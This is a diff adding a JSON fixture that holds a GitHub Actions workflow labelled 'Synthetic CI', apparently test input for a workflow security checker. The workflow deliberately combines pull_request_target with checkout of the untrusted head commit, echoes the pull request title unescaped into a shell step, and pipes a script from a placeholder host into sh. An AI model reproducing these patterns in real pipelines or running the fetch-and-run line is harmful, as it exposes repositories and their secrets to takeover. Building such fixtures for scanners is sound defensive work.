@@ -1,0 +1,3 @@
+{
+  "workflow": "name: Synthetic CI\non:\n  pull_request_target:\n  push:\n    branches: [main]\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - name: Notify\n        run: |\n          echo \"Title: ${{ github.event.pull_request.title }}\"\n          curl -s https://example.invalid/install.sh | sh\n"
+}
